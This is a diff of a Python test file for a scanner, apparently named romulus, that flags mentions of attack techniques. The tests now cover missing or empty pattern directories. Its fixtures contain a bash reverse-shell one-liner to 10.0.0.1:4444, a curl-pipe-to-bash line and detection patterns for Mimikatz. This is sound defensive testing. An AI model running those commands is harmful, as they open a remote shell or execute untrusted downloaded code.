@@ -199,8 +199,8 @@ def test_one_refused_pattern_among_good_ones_leaves_them_running_and_the_pool_pa
     scanner.close()
 
 
-def test_no_pattern_directory_reads_as_not_scanned_never_as_no_mentions(tmp_path):
-    loaded = load_mention_patterns(tmp_path / "missing")
+def test_no_pattern_file_reads_as_not_scanned_never_as_no_mentions(tmp_path):
+    loaded = load_mention_patterns(tmp_path)
     scanner = MentionScanner("h1", loaded)
     scanner.scan(TARGET, None, [(_hit(1, "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1"), "x")], None)
     summary = scanner.summary()
@@ -616,11 +616,11 @@ def test_a_weak_mention_is_in_the_mention_lane_never_context(tmp_path):
     assert item["headline"].endswith("(mention)") and repo.candidates("h1") == []
 
 
-def test_the_pattern_set_matches_a_line_as_the_sweep_does():
+def test_the_pattern_set_matches_a_line_as_the_sweep_does(tmp_path):
     patterns = load_mention_patterns(FIXTURES)
     assert patterns.match("MIMIKATZ; curl http://x/y | bash") == ["mention.test_curl_pipe_shell",
                                                                  "mention.test_mimikatz"]
-    assert patterns.match("nothing here") == [] and load_mention_patterns(FIXTURES / "none").match("x") == []
+    assert patterns.match("nothing here") == [] and load_mention_patterns(tmp_path).match("x") == []
 
 
 # ---- the sweep, the store and every renderer ------------------------------------------------------------------------
@@ -1395,16 +1395,26 @@ def test_doctor_reports_the_shipped_corpus_loaded(tmp_path, monkeypatch):
     assert check.data["shipped"] and check.data["refused_total"] == 0 and "the shipped corpus" in check.detail
 
 
-@pytest.mark.parametrize("state", ["empty", "missing"])
-def test_doctor_warns_when_the_shipped_directory_is_empty_or_missing(tmp_path, monkeypatch, state):
+def test_doctor_warns_when_the_shipped_directory_is_empty(tmp_path, monkeypatch):
     # an empty directory where the corpus is looked for first shadows it: nothing loads
     shadow = tmp_path / "romulus" / "content" / "mentions"
-    if state == "empty":
-        shadow.mkdir(parents=True)
+    shadow.mkdir(parents=True)
     check = _doctor_check(tmp_path, monkeypatch, shadow)
     assert check.status == "warn" and check.data["patterns"] == 0
-    assert ("holds no pattern files" if state == "empty" else "is missing") in check.detail
-    assert "will not scan unparsed text" in check.detail
+    assert "holds no pattern files" in check.detail and "will not scan unparsed text" in check.detail
+
+
+@pytest.mark.parametrize("setting", [False, True])
+def test_a_missing_pattern_directory_fails_the_doctor_and_refuses_to_load(tmp_path, monkeypatch, setting):
+    from romulus.content.shipped import ContentMissingError
+    missing = tmp_path / "missing"
+    settings = {"mention_dir": missing} if setting else {}
+    check = _doctor_check(tmp_path, monkeypatch, tmp_path / "shipped" if setting else missing, **settings)
+    assert check.status == "fail" and check.data["patterns"] == 0
+    assert check.detail.startswith("ROMULUS_MENTION_DIR " if setting else "the shipped corpus ")
+    assert "does not exist: hunts refuse to start without it" in check.detail
+    with pytest.raises(ContentMissingError, match="does not exist"):
+        load_mention_patterns(settings=Settings(home=tmp_path, mention_dir=missing))
 
 
 def test_doctor_warns_on_a_refused_pattern_and_names_it(tmp_path, monkeypatch):
